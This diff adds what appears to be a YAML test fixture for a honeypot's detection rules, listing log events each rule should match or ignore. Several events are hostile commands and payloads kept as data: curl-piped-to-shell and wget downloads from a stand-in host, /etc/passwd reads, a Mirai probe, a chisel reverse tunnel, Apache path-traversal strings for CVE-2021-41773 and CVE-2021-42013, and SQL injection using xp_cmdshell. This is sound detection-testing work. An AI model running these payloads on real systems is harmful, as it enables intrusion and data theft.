@@ -1,0 +1,176 @@
+MLS001:
+  match:
+    - {protocol: telnet, action: uname -a, kind: command, user: root, cve: CVE-2026-24061}
+    - {protocol: telnet, action: Root login successful, user: root, cve: CVE-2026-24061}
+  ignore:
+    - {protocol: telnet, action: Login failed, user: root, cve: CVE-2026-24061}
+    - {protocol: telnet, action: uname -a, kind: command, user: user}
+
+MLS002:
+  match:
+    - {protocol: ftp, action: Login failed, user: backup}
+  ignore:
+    - {protocol: ftp, action: Login successful, user: share}
+    - {protocol: ssh, action: Login failed, user: root}
+
+MLS003:
+  match:
+    - {protocol: ftp, action: LIST, user: share}
+    - {protocol: ftp, action: PUT /malware.sh (10 bytes), user: share}
+    - {protocol: ftp, action: GET /secret.txt (failed), user: share}
+    - {protocol: ftp, action: DELETE malware.sh, user: share}
+    - {protocol: ftp, action: RMDIR backup, user: share}
+  ignore:
+    - {protocol: ftp, action: Connection established}
+    - {protocol: ftp, action: CD backup, user: share}
+    - {protocol: http, action: GET, path: /}
+
+MLS004:
+  match:
+    - {protocol: ftp, action: Login successful, user: share}
+  ignore:
+    - {protocol: ftp, action: Login failed, user: share}
+    - {protocol: ssh, action: Login successful, user: user}
+
+MLS005:
+  match:
+    - {protocol: http, action: GET, path: /products, status: 404}
+  ignore:
+    - {protocol: http, action: GET, path: /assets/style.css, status: 200}
+    - {protocol: http, action: GET, path: /favicon.ico, status: 200}
+    - {protocol: http, action: id, kind: command, cve: CVE-2021-41773}
+
+MLS006:
+  match:
+    - {protocol: http, action: GET, path: /wp-login.php, status: 404}
+    - {protocol: http, action: GET, path: /.env, status: 404}
+    - {protocol: http, action: GET, path: /.git/config, status: 404}
+  ignore:
+    - {protocol: http, action: GET, path: /index.html, status: 200}
+
+MLS007:
+  match:
+    - {protocol: modbus, action: Write request - Write Single Register}
+  ignore:
+    - {protocol: modbus, action: Read request - Read Holding Registers}
+
+MLS008:
+  match:
+    - {protocol: ssh, action: Login failed, user: root, port: 40001}
+  ignore:
+    - {protocol: ssh, action: Login successful, user: user, port: 40001}
+    - {protocol: ssh, action: echo Failed, kind: command, user: user}
+
+MLS009:
+  match:
+    - {protocol: ssh, action: "curl http://198.51.100.200/x.sh | sh", kind: command, user: user}
+    - {protocol: ssh, action: whoami, kind: command, user: user}
+  ignore:
+    - {protocol: ssh, action: ls -la, kind: command, user: user}
+    - {protocol: telnet, action: whoami, kind: command, user: user}
+
+MLS010:
+  match:
+    - {protocol: ssh, action: Login successful, user: user, port: 40001}
+  ignore:
+    - {protocol: ssh, action: Login failed, user: user, port: 40001}
+    - {protocol: ssh, action: echo successful, kind: command, user: user}
+
+MLS011:
+  match:
+    - {protocol: telnet, action: Login successful, user: user}
+  ignore:
+    - {protocol: telnet, action: Login failed, user: user}
+    - {protocol: telnet, action: echo successful, kind: command, user: user}
+
+MLS012:
+  match:
+    - {protocol: http, action: GET, path: /nmaplowercheck1780308240, status: 404}
+    - {protocol: http, action: GET, path: /, user-agent: Mozilla/5.0 (compatible; Nmap Scripting Engine)}
+    - {protocol: ssh, action: Login failed, user: nmap}
+  ignore:
+    - {protocol: http, action: GET, path: /, user-agent: Mozilla/5.0}
+
+MLS013:
+  match:
+    - {protocol: telnet, action: Login failed, user: root}
+  ignore:
+    - {protocol: telnet, action: Login successful, user: user}
+    - {protocol: telnet, action: echo Login failed, kind: command, user: user}
+
+MLS014:
+  match:
+    - {protocol: mqtt, action: 'Publish to "cmd/x" (5 bytes)', user: bot1}
+    - {protocol: mqtt, action: 'Subscribe to "#"', user: bot1}
+  ignore:
+    - {protocol: mqtt, action: 'Subscribe to "home/temperature"', user: bot1}
+    - {protocol: mqtt, action: Client connected}
+
+MLS015:
+  match:
+    - {protocol: telnet, action: /bin/busybox MIRAI, kind: command, user: user}
+    - {protocol: telnet, action: "cat /etc/passwd; wget http://198.51.100.200/m", kind: command, user: user}
+  ignore:
+    - {protocol: telnet, action: ls -la, kind: command, user: user}
+    - {protocol: ssh, action: whoami, kind: command, user: user}
+
+MLS016:
+  match:
+    - {protocol: http, action: GET, path: /cgi-bin/.%2e/etc/passwd, status: 404, cve: CVE-2021-41773}
+    - {protocol: http, action: GET, path: /cgi-bin/%%32%65%%32%65/etc/passwd, status: 404, cve: CVE-2021-42013}
+  ignore:
+    - {protocol: http, action: GET, path: /cgi-bin/test, status: 404}
+    - {protocol: http, action: id, kind: command, cve: CVE-2021-41773}
+
+MLS017:
+  match:
+    - {protocol: http, action: GET, path: /icons/.%2e/.%2e/etc/passwd, status: 200, cve: CVE-2021-41773}
+  ignore:
+    - {protocol: http, action: GET, path: /icons/.%2e/.%2e/etc/passwd, status: 403, cve: CVE-2021-41773}
+    - {protocol: http, action: POST, path: /cgi-bin/.%2e/.%2e/bin/sh, status: 200, cve: CVE-2021-41773}
+    - {protocol: http, action: id, kind: command, status: 200, cve: CVE-2021-41773}
+
+MLS018:
+  match:
+    - {protocol: http, action: id, kind: command, status: 200, cve: CVE-2021-41773}
+  ignore:
+    - {protocol: http, action: POST, path: /cgi-bin/.%2e/.%2e/bin/sh, status: 200, cve: CVE-2021-41773}
+    - {protocol: ssh, action: id, kind: command, user: user}
+
+MLS019:
+  match:
+    - {protocol: ssh, action: ./artex --help, kind: command, user: user}
+    - {protocol: http, action: GET, path: /, user-agent: artex/1.0}
+    - {protocol: ftp, action: Login failed, user: artex}
+  ignore:
+    - {protocol: ssh, action: ls /var/tmp, kind: command, user: user}
+    - {protocol: http, action: GET, path: /, user-agent: Mozilla/5.0}
+
+MLS020:
+  match:
+    - {protocol: ssh, action: curl http://abc.oast.fun, kind: command, user: user}
+    - {protocol: http, action: GET, path: "/?x=http://abc.interact.sh", status: 200}
+  ignore:
+    - {protocol: ssh, action: curl http://198.51.100.200/x, kind: command, user: user}
+
+MLS021:
+  match:
+    - {protocol: ssh, action: ./chisel client 198.51.100.200:8080 R:socks, kind: command, user: user}
+  ignore:
+    - {protocol: http, action: GET, path: /chisel, status: 404}
+    - {protocol: ssh, action: ls -la, kind: command, user: user}
+
+MLS022:
+  match:
+    - {protocol: ssh, action: curl https://api.openai.com/v1/models, kind: command, user: user}
+  ignore:
+    - {protocol: http, action: GET, path: /api.openai.com, status: 404}
+    - {protocol: ssh, action: curl https://example.com, kind: command, user: user}
+
+MLS023:
+  match:
+    - {protocol: http, action: GET, path: "/?id=1;EXEC%20xp_cmdshell('id')", status: 200}
+    - {protocol: http, action: GET, path: "/?id=1%20INTO%20OUTFILE%20'/tmp/x'", status: 200}
+  ignore:
+    - {protocol: http, action: GET, path: "/?id=1", status: 200}
+    - {protocol: http, action: echo outfile, kind: command, cve: CVE-2021-41773}
